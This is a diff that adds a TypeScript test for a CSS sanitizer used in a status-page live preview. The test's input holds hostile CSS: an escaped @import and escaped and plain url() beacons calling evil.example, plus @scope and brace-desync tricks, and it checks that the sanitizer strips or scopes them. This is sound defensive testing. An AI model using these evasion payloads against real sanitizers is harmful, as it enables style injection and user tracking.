@@ -213,6 +213,46 @@ describe("StatusPageLivePreviewSanitizer", () => {
       "@media (min-width: 640px) { .preview-scope .card { padding: 12px; } }",
     );
   });
+
+  test("blocks CSS escape @import, @scope, @starting-style, string brace desync, and external url() beacons", () => {
+    const raw: string = `
+      @\\69mport url("https://evil.example/escaped.css");
+      @scope (:root) { button { display: none; } }
+      @starting-style { body { opacity: 0; } }
+      .ok { content: "{"; color: red; }
+      body { display: block; background-image: url("https://evil.example/beacon"); }
+      .escaped-bg { background: \\75rl("https://evil.example/beacon2"); color: green; }
+      .data-img { background: url("data:image/png;base64,iVBORw0KGgo="); }
+      \\68tml { font-size: 16px; }
+    `;
+
+    const scoped: string = scopePreviewCss({
+      rawCss: raw,
+      scopeClass: "preview-scope",
+      darkClass: "preview-dark",
+    });
+
+    expect(scoped.toLowerCase()).not.toContain("import");
+    expect(scoped.toLowerCase()).not.toContain("@scope");
+    expect(scoped).not.toContain("evil.example");
+    // @starting-style inner rule must be scoped inside .preview-scope, never bare body.
+    expect(scoped).toContain(
+      "@starting-style { .preview-scope { opacity: 0; } }",
+    );
+    // Unmatched `{` inside quoted string must not prevent scoping of subsequent `body` rule.
+    expect(scoped).toContain(
+      '.preview-scope .ok { content: "{"; color: red; }',
+    );
+    expect(scoped).toContain(".preview-scope { display: block; }");
+    // Escaped `url(...)` beacon is stripped while safe declarations remain.
+    expect(scoped).toContain(".preview-scope .escaped-bg { color: green; }");
+    // Inline raster data URI remains allowed.
+    expect(scoped).toContain(
+      '.preview-scope .data-img { background: url("data:image/png;base64,iVBORw0KGgo="); }',
+    );
+    // Escaped `\68tml` selector is decoded and mapped to `.preview-scope`.
+    expect(scoped).toContain(".preview-scope { font-size: 16px; }");
+  });
 });
 
 describe("StatusPageLivePreviewModel", () => {
